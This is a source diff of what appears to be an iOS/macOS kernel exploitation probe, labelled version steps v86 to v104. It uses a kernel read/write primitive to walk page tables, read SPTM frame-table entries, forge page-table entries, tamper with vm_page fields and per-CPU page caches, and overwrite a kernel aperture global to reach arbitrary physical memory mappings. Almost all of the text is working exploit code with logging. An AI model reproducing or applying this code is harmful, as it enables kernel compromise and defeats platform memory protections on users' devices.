@@ -72,9 +72,16 @@ static void PLog(NSString *format, ...)
     }
     if (gLogFh) {
         NSData *d = [[line stringByAppendingString:@"\n"] dataUsingEncoding:NSUTF8StringEncoding];
-        if (d) [gLogFh writeData:d];
-        if ([line containsString:@"F86"] || [line containsString:@"F29"] ||
-            [line containsString:@"F74"] || [line containsString:@"F91"]) {
+        if (d) {
+            @try {
+                [gLogFh writeData:d];
+            } @catch (NSException *e) {
+                // disk full / file handle invalid: never crash the probe on logging
+                gLogFh = nil;
+            }
+        }
+        if (gLogFh && ([line containsString:@"F86"] || [line containsString:@"F29"] ||
+            [line containsString:@"F74"] || [line containsString:@"F91"])) {
             int fd = gLogFh.fileDescriptor;
             if (fd >= 0) fsync(fd);
         }
@@ -7399,7 +7406,7 @@ static volatile uint64_t g_f15last[8];
 static void *F15FaultThread(void *arg)
 {
     int tid = (int)(intptr_t)arg;
-    const size_t span = (size_t)16 << 30;     // 16GB VA per round
+    const size_t span = (size_t)4 << 30;     // 16GB VA per round
     const size_t stride = (size_t)0x2000000;  // 32MB -> fresh L3 table
     while (g_f15run) {
         void *p = mmap(NULL, span, PROT_READ | PROT_WRITE,
@@ -7850,6 +7857,17 @@ static void Stage3Unpin32Entry(void)
                             RawRead(bk + 0x1b0, &off, 8);
                         PLog(@"F85 S%d=%#llx pte=%#llx cnt=%llu q8e8=%016llx back=%#llx cd1b0=%#llx",
                              c, v1, p, cnt, q, bk, off);
+                        if (getenv("F85PTE") && p) {
+                            uint64_t ppa = p - delta, pfpn = ppa >> 14;
+                            uint64_t pf = 0xfffffdf000000000ULL + (pfpn - 0x4001293ULL) * 16ULL;
+                            uint64_t pw[2]; memset(pw, 0, sizeof pw);
+                            BOOL pfok = RawRead(pf, pw, 16);
+                            uint64_t c0[4]; memset(c0, 0, sizeof c0); RawRead(p, c0, 32);
+                            PLog(@"F85 S%d CACHEDPA=%#llx ok=%d type=%u rd=%u wx=%u w0=%016llx w1=%016llx c0=%016llx/%016llx/%016llx/%016llx",
+                                 c, ppa, pfok, (unsigned)((pw[0] >> 16) & 0xff),
+                                 (unsigned)(pw[1] & 0xffffffff), (unsigned)((pw[1] >> 32) & 0xffffffff),
+                                 pw[0], pw[1], c0[0], c0[1], c0[2], c0[3]);
+                        }
                     }
                 }
                 // r3 (0xfffffe000b792710+slide) and r4 (0xfffffe000b8e9c40+slide)
@@ -7946,81 +7964,881 @@ static void Stage3Unpin32Entry(void)
                     PLog(@"F86 pinCpu=%d okpin=%d", pinCpu, okpin);
                     uint64_t pb = pcpu;
                     PLog(@"F86 v68 pagesPtr=%#llx pagesEnd=%#llx", pagesPtr, pagesEnd);
-                    // ---- v86: DIRECT PTE WRITE.  Our L3 page table (vpa[0])
-                    // is FTE type=20 (XNU_PAGE_TABLE); SPTM blocks EL1 CPU
-                    // stores to it, but KRW write is ANE DMA (bypasses EL1
-                    // MMU).  F84 already proved KRW can write type=11 page
-                    // tables; this tries the same on our own L3 table:
-                    //   1) mmap 16KB, write marker, walk its PA
-                    //   2) pick an empty L3 entry + an existing PTE as template
-                    //   3) kmax64(vpa[0]+delta+eidx*8, newPTE)  (entry==0 so
-                    //      max(0,pte)==pte; no race: nobody else touches it)
-                    //   4) read back PTE, then read the VA -> expect marker
+                    // ---- v88: per-CPU page-table-page cache hijack (no race).
+                    // Offline RE (24A437): 0xfffffe000ada6090 = per-CPU PTE-page
+                    // cache pop (S=[tpidr+0x1b8]; S+0x8f8 cached page VA,
+                    // S+0x900 count); 0xfffffe000ada5c30 = push/install (writes
+                    // cached page PA into a PTE slot).  The cached pages are
+                    // FTE type=11 (XNU_DEFAULT) free pages; the fault path pops
+                    // one and installs it as an L3 table (SPTM retypes it to
+                    // type=20).  Hijack S+0x8f8 -> our type=20 page P: the next
+                    // anon fault pops P and installs it as an L3 table; kernel
+                    // then writes PTE(s) into P itself.
                     {
+                        uint64_t pva[4] = {0,0,0,0};
+                        for (int i = 0; i < 4; ++i) {
+                            uint64_t q[4]; memset(q, 0, sizeof q);
+                            if (vpa[i]) RawRead(vpa[i] + delta, q, 32);
+                            pva[i] = q[0];
+                            PLog(@"F86 v88 vpa%d=%#llx q=%016llx/%016llx/%016llx/%016llx",
+                                 i, vpa[i], q[0], q[1], q[2], q[3]);
+                        }
+                        // v92: kernel-valid VA alias for the L3 page (type=20)
+                        // and delta-window writability for a type=11 page.
+                        // v94: pin to a core (THREAD_AFFINITY_POLICY tag) and
+                        // measure how long the per-CPU +0x38 slot stays 0
+                        // after kzero64 (idle-core window measurement).
+                        // v95: measure refill latency of ALL five per-CPU slots
+                        // (+0x20/+0x28/+0x30/+0x38/+0x40).  v94 only measured
+                        // +0x38; the other slots may be colder (usable for
+                        // injection without a race).
+                        // v96: raise the aperture base global (0xfffffe0007e817a0)
+                        // to UINT64_MAX via kmax64, then try the delta-window PTE
+                        // write again.  If the global is writable (__DATA_CONST may
+                        // be RO after boot -> panic), the aperture check passes for
+                        // the delta window and the PTE write becomes possible.
+                        // v97: change the +0x40 chain head vm_page's pnum so the
+                        // "allocate new L3 table" path (0xad90814 -> 0xada59a4 ->
+                        // vm_page_alloc(0/2) pops +0x40 chain -> 0xb47b460 sptm_retype)
+                        // retypes OUR target PA page to type=20.
+                        // v98: verify whether the +0x40 chain-head vm_page, once
+                        // popped by the new-L3-table path (0xad90814), gets
+                        // sptm_retype'd to type=20 (read its FTE before/after fault).
+                        // v99: v98 corrected — the "new L3 table" path (0xada59a4)
+                        // pops the +0x38 SINGLE slot (thread->0xc8 bit2 set), not
+                        // the +0x40 chain.  Read the +0x38 slot vm_page, compute its
+                        // PA, check its FTE before/after a fault that needs a new L3.
+                        // v101: check whether the F15-style fault (16GB span, 32MB
+                        // stride, fresh L3 per 2MB slot) creates L3 tables with FTE
+                        // type=20 (retype path) or type=11 (pop path).
+                        // v102: v101 showed fresh L3 tables are FTE type=11 (not
+                        // retyped to 20).  Test whether a type=11 page's delta-window
+                        // is WRITABLE (v86 showed type=20 is read-only).  If yes,
+                        // we can write PTE directly into our own type=11 L3 table.
+                        // v103: v102 PROVED a type=11 L3-table page's delta window is
+                        // WRITABLE (kmax64 wrote 0xffffffffffffffff into its PTE slot,
+                        // no panic).  So: write a real PTE pointing to a known PA and
+                        // read the VA -> arbitrary physical mapping (7.4).
+                        // v104: v103 showed lvl=2 is a LEAF PTE (3-level tables) ->
+                        // "l3pa" was a DATA page, not the L3 table.  The real L3
+                        // table page is the L2 table (lvl=1 entry & mask).  Check its
+                        // FTE type and whether its delta window is writable.
+                        if (getenv("F86V104") != NULL) {
+                            krw_transport_quiesce(2000);
+                            size_t span = (size_t)16 << 30;
+                            size_t stride = (size_t)0x2000000;
+                            void *fm = mmap(NULL, span, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANON|MAP_NORESERVE, -1, 0);
+                            if (fm == MAP_FAILED) { PLog(@"F86 v104 mmap fail"); exit(0); }
+                            volatile char *b = (volatile char *)fm;
+                            for (size_t off = 0; off < span; off += stride) b[off] = 0x41;
+                            uint64_t va = (uint64_t)fm;
+                            uint64_t tva = rootVA; uint64_t l3tab = 0; uint64_t l2ent = 0; int okw = 1;
+                            for (int lvl = 0; lvl < 2; ++lvl) {
+                                uint64_t idx = (va >> (lvl==0?36:25)) & 0x7ffULL;
+                                uint64_t e = 0;
+                                if (!RawRead(tva + idx*8, &e, 8) || (e&3)!=3) { okw = 0; break; }
+                                if (lvl == 0) tva = (e & 0x0000ffffffffc000ULL) + delta;
+                                else { l2ent = e; l3tab = e & 0x0000ffffffffc000ULL; }
+                            }
+                            PLog(@"F86 v104 walk ok=%d l2ent=%016llx l3tab=%#llx", okw, l2ent, l3tab);
+                            if (okw && l3tab) {
+                                uint64_t fpn = l3tab >> 14;
+                                uint64_t f = 0xfffffdf000000000ULL + (fpn - 0x4001293ULL) * 16ULL;
+                                uint64_t w2[2]; memset(w2, 0, sizeof w2);
+                                RawRead(f, w2, 16);
+                                PLog(@"F86 v104 L3TAB FTE type=%u rd=%u wx=%u w0=%016llx w1=%016llx",
+                                     (unsigned)((w2[0] >> 16) & 0xff),
+                                     (unsigned)(w2[1] & 0xffffffff), (unsigned)((w2[1] >> 32) & 0xffffffff),
+                                     w2[0], w2[1]);
+                                uint64_t q[4]; memset(q, 0, sizeof q);
+                                RawRead(l3tab + delta, q, 32);
+                                PLog(@"F86 v104 l3tab[0..3]=%016llx %016llx %016llx %016llx", q[0], q[1], q[2], q[3]);
+                                // test delta write on an empty slot of the L3 table
+                                uint64_t slot = l3tab + delta + 2047ULL*8ULL;
+                                uint64_t before = 0; RawRead(slot, &before, 8);
+                                int w = krw_kmax64(slot, 0xffffffffffffffffULL);
+                                uint64_t after = 0; RawRead(slot, &after, 8);
+                                PLog(@"F86 v104 delta kmax=%d before=%016llx after=%016llx", w, before, after);
+                                krw_transport_quiesce(3000);
+                            }
+                            PLog(@"F86 v104 done");
+                            UATWriteReport(@"stage3_unpin32.log");
+                            exit(0);
+                        }
+                        if (getenv("F86V103") != NULL) {
+                            krw_transport_quiesce(2000);
+                            // target page P: our own mmap page with marker
+                            void *mp = mmap(NULL, 16384, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANON, -1, 0);
+                            uint64_t tgtPA = 0;
+                            if (mp != MAP_FAILED) {
+                                memset(mp, 0, 16384);
+                                *(volatile uint64_t *)mp = 0x5047474747475050ULL; // "PGGGGGPP"
+                                uint64_t tva = rootVA; int okp = 1;
+                                for (int lvl = 0; lvl < 3; ++lvl) {
+                                    uint64_t idx = (((uint64_t)mp) >> (lvl==0?36:(lvl==1?25:14))) & 0x7ffULL;
+                                    uint64_t e = 0;
+                                    if (!RawRead(tva + idx*8, &e, 8) || (e&3)!=3) { okp = 0; break; }
+                                    if (lvl < 2) tva = (e & 0x0000ffffffffc000ULL) + delta;
+                                    else tgtPA = e & 0x0000ffffffffc000ULL;
+                                }
+                                if (!okp) tgtPA = 0;
+                            }
+                            PLog(@"F86 v103 target=%p tgtPA=%#llx", mp, tgtPA);
+                            // fresh 1GB region -> type=11 L3 table page
+                            size_t span = (size_t)16 << 30;
+                            size_t stride = (size_t)0x2000000;
+                            void *fm = mmap(NULL, span, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANON|MAP_NORESERVE, -1, 0);
+                            if (fm == MAP_FAILED || !tgtPA) { PLog(@"F86 v103 setup fail"); exit(0); }
+                            volatile char *b = (volatile char *)fm;
+                            for (size_t off = 0; off < span; off += stride) b[off] = 0x41;
+                            uint64_t va = (uint64_t)fm;
+                            uint64_t tva = rootVA; uint64_t l3pa = 0; int okw = 1;
+                            for (int lvl = 0; lvl < 3; ++lvl) {
+                                uint64_t idx = (va >> (lvl==0?36:(lvl==1?25:14))) & 0x7ffULL;
+                                uint64_t e = 0;
+                                if (!RawRead(tva + idx*8, &e, 8) || (e&3)!=3) { okw = 0; break; }
+                                if (lvl < 2) tva = (e & 0x0000ffffffffc000ULL) + delta;
+                                else l3pa = e & 0x0000ffffffffc000ULL;
+                            }
+                            PLog(@"F86 v103 fm=%p l0=%llu l1=%llu l2=%llu walk ok=%d l3pa=%#llx",
+                                 fm, ((uint64_t)fm >> 36) & 0x7ffULL, ((uint64_t)fm >> 25) & 0x7ffULL,
+                                 ((uint64_t)fm >> 14) & 0x7ffULL, okw, l3pa);
+                            if (okw && l3pa) {
+                                {
+                                    uint64_t q[4]; memset(q, 0, sizeof q);
+                                    RawRead(l3pa + delta, q, 32);
+                                    PLog(@"F86 v103 l3[0..3]=%016llx %016llx %016llx %016llx", q[0], q[1], q[2], q[3]);
+                                }
+                                // template PTE from an existing valid entry in this L3 table
+                                uint64_t tmpl = 0;
+                                for (int i = 0; i < 512; ++i) {
+                                    uint64_t e = 0;
+                                    if (RawRead(l3pa + delta + (uint64_t)i*8, &e, 8) && (e & 3) == 3) { tmpl = e; break; }
+                                }
+                                uint64_t newPte = (tmpl & ~0x0000ffffffffc000ULL) | (tgtPA & 0x0000ffffffffc000ULL);
+                                PLog(@"F86 v103 tmpl=%016llx newPte=%016llx", tmpl, newPte);
+                                // pick an empty slot in this L3 table
+                                int eidx = -1;
+                                for (int i = 511; i >= 0; --i) {
+                                    uint64_t e = 0;
+                                    if (RawRead(l3pa + delta + (uint64_t)i*8, &e, 8) && e == 0) { eidx = i; break; }
+                                }
+                                PLog(@"F86 v103 eidx=%d", eidx);
+                                if (eidx >= 0 && tmpl) {
+                                    uint64_t slotVa = l3pa + delta + (uint64_t)eidx*8;
+                                    int w = krw_kmax64(slotVa, newPte);
+                                    uint64_t back = 0; RawRead(slotVa, &back, 8);
+                                    PLog(@"F86 v103 kmax=%d back=%016llx match=%d", w, back, back == newPte);
+                                    if (back == newPte) {
+                                        // the VA covered by this L3 table at index eidx:
+                                        // fm is the 1GB-aligned base? compute VA from fm's 1GB base
+                                        uint64_t base1g = (uint64_t)fm & ~((uint64_t)0x3fffffffULL);
+                                        uint64_t testVa = base1g + (uint64_t)eidx * 16384ULL;
+                                        PLog(@"F86 v103 testVa=%#llx", testVa);
+                                        volatile uint64_t *tv = (volatile uint64_t *)testVa;
+                                        uint64_t v = 0;
+                                        if (sigsetjmp(g_f86jb, 1) == 0) { g_f86jb_ok = 1; v = tv[0]; g_f86jb_ok = 0; }
+                                        else { g_f86jb_ok = 0; PLog(@"F86 v103 segv"); }
+                                        PLog(@"F86 v103 READ v=%016llx want=5047474747475050 HIT=%d", v, v == 0x5047474747475050ULL);
+                                    }
+                                }
+                            }
+                            krw_transport_quiesce(3000);
+                            PLog(@"F86 v103 done");
+                            UATWriteReport(@"stage3_unpin32.log");
+                            exit(0);
+                        }
+                        if (getenv("F86V102") != NULL) {
+                            krw_transport_quiesce(2000);
+                            size_t span = (size_t)16 << 30;
+                            size_t stride = (size_t)0x2000000;
+                            void *fm = mmap(NULL, span, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANON|MAP_NORESERVE, -1, 0);
+                            if (fm == MAP_FAILED) { PLog(@"F86 v102 mmap fail"); exit(0); }
+                            volatile char *b = (volatile char *)fm;
+                            for (size_t off = 0; off < span; off += stride) b[off] = 0x41;
+                            uint64_t va = (uint64_t)fm;
+                            uint64_t tva = rootVA; uint64_t l3pa = 0; int okw = 1;
+                            for (int lvl = 0; lvl < 3; ++lvl) {
+                                uint64_t idx = (va >> (lvl==0?36:(lvl==1?25:14))) & 0x7ffULL;
+                                uint64_t e = 0;
+                                if (!RawRead(tva + idx*8, &e, 8) || (e&3)!=3) { okw = 0; break; }
+                                if (lvl < 2) tva = (e & 0x0000ffffffffc000ULL) + delta;
+                                else l3pa = e & 0x0000ffffffffc000ULL;
+                            }
+                            PLog(@"F86 v102 walk ok=%d l3pa=%#llx", okw, l3pa);
+                            if (okw && l3pa) {
+                                uint64_t fpn = l3pa >> 14;
+                                uint64_t f = 0xfffffdf000000000ULL + (fpn - 0x4001293ULL) * 16ULL;
+                                uint64_t w2[2]; memset(w2, 0, sizeof w2);
+                                RawRead(f, w2, 16);
+                                PLog(@"F86 v102 L3 FTE type=%u rd=%u wx=%u",
+                                     (unsigned)((w2[0] >> 16) & 0xff),
+                                     (unsigned)(w2[1] & 0xffffffff), (unsigned)((w2[1] >> 32) & 0xffffffff));
+                                // write a high empty PTE slot via delta window
+                                uint64_t slot = l3pa + delta + 2047ULL * 8ULL;
+                                uint64_t before = 0;
+                                RawRead(slot, &before, 8);
+                                PLog(@"F86 v102 slot=%#llx before=%016llx", slot, before);
+                                int w = krw_kmax64(slot, 0xffffffffffffffffULL);
+                                uint64_t after = 0;
+                                RawRead(slot, &after, 8);
+                                PLog(@"F86 v102 delta kmax=%d after=%016llx", w, after);
+                                krw_transport_quiesce(3000);
+                            }
+                            PLog(@"F86 v102 done");
+                            UATWriteReport(@"stage3_unpin32.log");
+                            exit(0);
+                        }
+                        if (getenv("F86V101") != NULL) {
+                            krw_transport_quiesce(2000);
+                            size_t span = (size_t)16 << 30;
+                            size_t stride = (size_t)0x2000000;
+                            void *fm = mmap(NULL, span, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANON|MAP_NORESERVE, -1, 0);
+                            PLog(@"F86 v101 fm=%p", fm);
+                            if (fm != MAP_FAILED) {
+                                volatile char *b = (volatile char *)fm;
+                                int touched = 0;
+                                for (size_t off = 0; off < span; off += stride) { b[off] = 0x41; touched++; }
+                                PLog(@"F86 v101 touched=%d", touched);
+                                // walk the first touched VA and read its L3 FTE
+                                uint64_t va = (uint64_t)fm;
+                                uint64_t tva = rootVA; uint64_t l3pa = 0; int okw = 1;
+                                for (int lvl = 0; lvl < 3; ++lvl) {
+                                    uint64_t idx = (va >> (lvl==0?36:(lvl==1?25:14))) & 0x7ffULL;
+                                    uint64_t e = 0;
+                                    if (!RawRead(tva + idx*8, &e, 8) || (e&3)!=3) { okw = 0; break; }
+                                    if (lvl < 2) tva = (e & 0x0000ffffffffc000ULL) + delta;
+                                    else l3pa = e & 0x0000ffffffffc000ULL;
+                                }
+                                PLog(@"F86 v101 walk ok=%d l3pa=%#llx", okw, l3pa);
+                                if (okw && l3pa) {
+                                    uint64_t fpn = l3pa >> 14;
+                                    uint64_t f = 0xfffffdf000000000ULL + (fpn - 0x4001293ULL) * 16ULL;
+                                    uint64_t w2[2]; memset(w2, 0, sizeof w2);
+                                    RawRead(f, w2, 16);
+                                    PLog(@"F86 v101 L3 FTE type=%u rd=%u wx=%u w0=%016llx w1=%016llx",
+                                         (unsigned)((w2[0] >> 16) & 0xff),
+                                         (unsigned)(w2[1] & 0xffffffff), (unsigned)((w2[1] >> 32) & 0xffffffff),
+                                         w2[0], w2[1]);
+                                }
+                            }
+                            krw_transport_quiesce(3000);
+                            PLog(@"F86 v101 done");
+                            UATWriteReport(@"stage3_unpin32.log");
+                            exit(0);
+                        }
+                        if (getenv("F86V99") != NULL) {
+                            krw_transport_quiesce(2000);
+                            uint64_t s38 = 0;
+                            RawRead(pcpu + 0x38, &s38, 8);
+                            uint64_t s40 = 0;
+                            RawRead(pcpu + 0x40, &s40, 8);
+                            PLog(@"F86 v99 slot40=%#llx slot38=%#llx", s40, s38);
+                            if (!s38) s38 = s40;
+                            uint64_t fp = 0; uint32_t fpn0 = 0;
+                            RawRead(0xfffffe0007e80000ULL + slide, &fpn0, 4);
+                            RawRead(0xfffffe0007e80010ULL + slide, &fp, 8);
+                            PLog(@"F86 v99 use=%#llx firstPnum=%#x pagesPtr=%#llx", s38, fpn0, fp);
+                            if (s38 && fp) {
+                                uint64_t idx = (s38 - fp) >> 6;
+                                uint64_t pnum = (uint64_t)fpn0 + idx;
+                                uint64_t PA = pnum << 14;
+                                uint64_t pf = 0xfffffdf000000000ULL + (pnum - 0x4001293ULL) * 16ULL;
+                                uint64_t pw[2]; memset(pw, 0, sizeof pw);
+                                RawRead(pf, pw, 16);
+                                PLog(@"F86 v99 s38_pnum=%llu PA=%#llx FTE_before type=%u rd=%u wx=%u",
+                                     (unsigned long long)pnum, PA,
+                                     (unsigned)((pw[0] >> 16) & 0xff),
+                                     (unsigned)(pw[1] & 0xffffffff), (unsigned)((pw[1] >> 32) & 0xffffffff));
+                                // fault a fresh region (new L3 needed) to trigger 0xad90814.
+                                // v99c: map 1GB NORESERVE and touch one page per 2MB to force
+                                // NEW L3 tables (L2 exists, L3 missing -> walk returns 7).
+                                size_t flen = (size_t)1 << 30;
+                                void *fm = mmap(NULL, flen, PROT_READ|PROT_WRITE,
+                                                MAP_PRIVATE|MAP_ANON|MAP_NORESERVE, -1, 0);
+                                PLog(@"F86 v99 fm=%p l1=%llu", fm, fm == MAP_FAILED ? 0ULL : ((uint64_t)fm >> 25) & 0x7ffULL);
+                                if (fm != MAP_FAILED) {
+                                    volatile char *b = (volatile char *)fm;
+                                    int touched = 0;
+                                    for (size_t off = 0; off < flen; off += 0x200000) {
+                                        b[off] = 0x41; touched++;
+                                    }
+                                    PLog(@"F86 v99 touched=%d", touched);
+                                    // v100: walk the faulted VA and read the L3 table page FTE
+                                    {
+                                        uint64_t va = (uint64_t)fm;
+                                        uint64_t tva = rootVA;
+                                        uint64_t l3pa = 0; int okw = 1;
+                                        for (int lvl = 0; lvl < 3; ++lvl) {
+                                            uint64_t idx = (va >> (lvl==0?36:(lvl==1?25:14))) & 0x7ffULL;
+                                            uint64_t e = 0;
+                                            if (!RawRead(tva + idx*8, &e, 8) || (e&3)!=3) { okw = 0; break; }
+                                            if (lvl < 2) tva = (e & 0x0000ffffffffc000ULL) + delta;
+                                            else l3pa = e & 0x0000ffffffffc000ULL;
+                                        }
+                                        PLog(@"F86 v100 walk ok=%d l3pa=%#llx", okw, l3pa);
+                                        if (okw && l3pa) {
+                                            uint64_t fpn = l3pa >> 14;
+                                            uint64_t f = 0xfffffdf000000000ULL + (fpn - 0x4001293ULL) * 16ULL;
+                                            uint64_t w2[2]; memset(w2, 0, sizeof w2);
+                                            RawRead(f, w2, 16);
+                                            PLog(@"F86 v100 L3 FTE type=%u rd=%u wx=%u w0=%016llx w1=%016llx",
+                                                 (unsigned)((w2[0] >> 16) & 0xff),
+                                                 (unsigned)(w2[1] & 0xffffffff), (unsigned)((w2[1] >> 32) & 0xffffffff),
+                                                 w2[0], w2[1]);
+                                        }
+                                    }
+                                }
+                                memset(pw, 0, sizeof pw);
+                                RawRead(pf, pw, 16);
+                                PLog(@"F86 v99 FTE_after type=%u rd=%u wx=%u w0=%016llx w1=%016llx",
+                                     (unsigned)((pw[0] >> 16) & 0xff),
+                                     (unsigned)(pw[1] & 0xffffffff), (unsigned)((pw[1] >> 32) & 0xffffffff),
+                                     pw[0], pw[1]);
+                                uint64_t s38b = 0, s40b = 0;
+                                RawRead(pcpu + 0x38, &s38b, 8);
+                                RawRead(pcpu + 0x40, &s40b, 8);
+                                PLog(@"F86 v99 slot38_after=%#llx changed=%d slot40_after=%#llx changed=%d",
+                                     s38b, s38b != s38, s40b, s40b != s40);
+                            }
+                            krw_transport_quiesce(3000);
+                            PLog(@"F86 v99 done");
+                            UATWriteReport(@"stage3_unpin32.log");
+                            exit(0);
+                        }
+                        if (getenv("F86V98") != NULL) {
+                            krw_transport_quiesce(2000);
+                            uint64_t ch = 0;
+                            RawRead(pcpu + 0x40, &ch, 8);
+                            uint64_t fp = 0; uint32_t fpn0 = 0;
+                            RawRead(0xfffffe0007e80000ULL + slide, &fpn0, 4);
+                            RawRead(0xfffffe0007e80010ULL + slide, &fp, 8);
+                            PLog(@"F86 v98 chain_head=%#llx firstPnum=%#x pagesPtr=%#llx", ch, fpn0, fp);
+                            if (ch && fp) {
+                                uint64_t idx = (ch - fp) >> 6;
+                                uint64_t pnum = (uint64_t)fpn0 + idx;
+                                uint64_t PA = pnum << 14;
+                                uint64_t pf = 0xfffffdf000000000ULL + (pnum - 0x4001293ULL) * 16ULL;
+                                uint64_t pw[2]; memset(pw, 0, sizeof pw);
+                                RawRead(pf, pw, 16);
+                                PLog(@"F86 v98 ch_pnum=%llu PA=%#llx FTE_before type=%u rd=%u wx=%u",
+                                     (unsigned long long)pnum, PA,
+                                     (unsigned)((pw[0] >> 16) & 0xff),
+                                     (unsigned)(pw[1] & 0xffffffff), (unsigned)((pw[1] >> 32) & 0xffffffff));
+                                // fault fresh region to trigger new-L3-table allocation
+                                size_t flen = 64u << 20;
+                                void *fm = mmap(NULL, flen, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANON, -1, 0);
+                                if (fm != MAP_FAILED) {
+                                    g_f86sp_base = (uint64_t)fm;
+                                    g_f86sp_next = 0;
+                                    g_f86sp_end = (int)(flen / 16384ULL);
+                                    g_f86sp_run = 1;
+                                    pthread_t ft[8];
+                                    for (int t = 0; t < 8; ++t) pthread_create(&ft[t], NULL, F86SpinWorker, NULL);
+                                    usleep(200000);
+                                    g_f86sp_run = 0;
+                                    for (int t = 0; t < 8; ++t) pthread_join(ft[t], NULL);
+                                    PLog(@"F86 v98 faulted=%d", g_f86sp_next);
+                                }
+                                memset(pw, 0, sizeof pw);
+                                RawRead(pf, pw, 16);
+                                PLog(@"F86 v98 FTE_after type=%u rd=%u wx=%u w0=%016llx w1=%016llx",
+                                     (unsigned)((pw[0] >> 16) & 0xff),
+                                     (unsigned)(pw[1] & 0xffffffff), (unsigned)((pw[1] >> 32) & 0xffffffff),
+                                     pw[0], pw[1]);
+                            }
+                            krw_transport_quiesce(3000);
+                            PLog(@"F86 v98 done");
+                            UATWriteReport(@"stage3_unpin32.log");
+                            exit(0);
+                        }
+                        if (getenv("F86V97") != NULL) {
+                            krw_transport_quiesce(2000);
+                            uint64_t ch = 0;
+                            RawRead(pcpu + 0x40, &ch, 8);
+                            PLog(@"F86 v97 chain_head=%#llx", ch);
+                            if (ch) {
+                                uint64_t q7 = 0;
+                                RawRead(ch + 0x38, &q7, 8);
+                                PLog(@"F86 v97 vm_page=%#llx q7=%016llx pnum=%u", ch, q7, (unsigned)(q7 >> 32));
+                                // target page: our mmap page P (type=11) -> prefill PTE
+                                void *mp = mmap(NULL, 16384, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANON, -1, 0);
+                                uint64_t P = 0;
+                                if (mp != MAP_FAILED) {
+                                    memset(mp, 0, 16384);
+                                    *(volatile uint64_t *)mp = 0x5050505050505050ULL;
+                                    uint64_t tva = rootVA; int ok = 1;
+                                    for (int lvl = 0; lvl < 3; ++lvl) {
+                                        uint64_t idx = (((uint64_t)mp) >> (lvl==0?36:(lvl==1?25:14))) & 0x7ffULL;
+                                        uint64_t e = 0;
+                                        if (!RawRead(tva + idx*8, &e, 8) || (e&3)!=3) { ok = 0; break; }
+                                        if (lvl < 2) tva = (e & 0x0000ffffffffc000ULL) + delta;
+                                        else P = e & 0x0000ffffffffc000ULL;
+                                    }
+                                    if (!ok) P = 0;
+                                }
+                                PLog(@"F86 v97 P=%#llx", P);
+                                if (P) {
+                                    uint64_t np = P >> 14;
+                                    uint64_t newq7 = (np << 32) | (q7 & 0xffffffffULL);
+                                    PLog(@"F86 v97 oldpnum=%u newpnum=%llu newq7=%016llx", (unsigned)(q7>>32), (unsigned long long)np, newq7);
+                                    int z = krw_kzero64(ch + 0x38);
+                                    int w = krw_kmax64(ch + 0x38, newq7);
+                                    uint64_t back = 0; RawRead(ch + 0x38, &back, 8);
+                                    PLog(@"F86 v97 kz=%d kmax=%d back=%016llx match=%d", z, w, back, back == newq7);
+                                    if (back == newq7) {
+                                        // trigger new L3 table allocation: mmap fresh region + fault
+                                        size_t flen = 64u << 20;
+                                        void *fm = mmap(NULL, flen, PROT_READ|PROT_WRITE, MAP_PRIVATE|MAP_ANON, -1, 0);
+                                        PLog(@"F86 v97 fm=%p", fm);
+                                        if (fm != MAP_FAILED) {
+                                            g_f86sp_base = (uint64_t)fm;
+                                            g_f86sp_next = 0;
+                                            g_f86sp_end = (int)(flen / 16384ULL);
+                                            g_f86sp_run = 1;
+                                            pthread_t ft[8];
+                                            for (int t = 0; t < 8; ++t) pthread_create(&ft[t], NULL, F86SpinWorker, NULL);
+                                            usleep(200000);
+                                            g_f86sp_run = 0;
+                                            for (int t = 0; t < 8; ++t) pthread_join(ft[t], NULL);
+                                            PLog(@"F86 v97 faulted=%d", g_f86sp_next);
+                                        }
+                                        uint64_t pfpn = P >> 14;
+                                        uint64_t pf = 0xfffffdf000000000ULL + (pfpn - 0x4001293ULL) * 16ULL;
+                                        uint64_t pw[2]; memset(pw, 0, sizeof pw);
+                                        RawRead(pf, pw, 16);
+                                        PLog(@"F86 v97 P FTE type=%u rd=%u wx=%u w0=%016llx w1=%016llx",
+                                             (unsigned)((pw[0] >> 16) & 0xff),
+                                             (unsigned)(pw[1] & 0xffffffff), (unsigned)((pw[1] >> 32) & 0xffffffff),
+                                             pw[0], pw[1]);
+                                    }
+                                }
+                            }
+                            krw_transport_quiesce(3000);
+                            PLog(@"F86 v97 done");
+                            UATWriteReport(@"stage3_unpin32.log");
+                            exit(0);
+                        }
+                        if (getenv("F86V96") != NULL) {
+                            uint64_t apBase = 0xfffffe0007e817a0ULL + slide;
+                            uint64_t before = 0, after = 0;
+                            RawRead(apBase, &before, 8);
+                            PLog(@"F86 v96 aperture_base=%#llx before=%016llx", apBase, before);
+                            int w = krw_kmax64(apBase, 0xffffffffffffffffULL);
+                            RawRead(apBase, &after, 8);
+                            PLog(@"F86 v96 kmax=%d after=%016llx", w, after);
+                            if (after == 0xffffffffffffffffULL) {
+                                PLog(@"F86 v96 aperture base raised OK; trying delta write");
+                                const uint64_t tableMask = 0x0000ffffffffc000ULL;
+                                uint64_t dt[2] = {0,0};
+                                RawRead(vpa[0] + delta, dt, 16);
+                                int eidx = -1;
+                                for (int i = 600; i < 2040; ++i) {
+                                    uint64_t v = 0; RawRead(vpa[0] + delta + (uint64_t)i * 8ULL, &v, 8);
+                                    if (v == 0) { eidx = i; break; }
+                                }
+                                PLog(@"F86 v96 eidx=%d dt=%016llx/%016llx", eidx, dt[0], dt[1]);
+                                if (eidx > 0) {
+                                    uint64_t tmpl = dt[0];
+                                    uint64_t newPte = (tmpl & ~tableMask) | (0x100000000ULL & tableMask);
+                                    uint64_t wrVa = vpa[0] + delta + (uint64_t)eidx * 8ULL;
+                                    int w2 = krw_kmax64(wrVa, newPte);
+                                    uint64_t got = 0; RawRead(wrVa, &got, 8);
+                                    PLog(@"F86 v96 delta kmax=%d wrVa=%#llx newPte=%016llx got=%016llx", w2, wrVa, newPte, got);
+                                }
+                            }
+                            krw_transport_quiesce(3000);
+                            PLog(@"F86 v96 done");
+                            UATWriteReport(@"stage3_unpin32.log");
+                            exit(0);
+                        }
+                        if (getenv("F86V95") != NULL) {
+                            const uint64_t offs[5] = {0x20, 0x28, 0x30, 0x38, 0x40};
+                            int reps = 1;
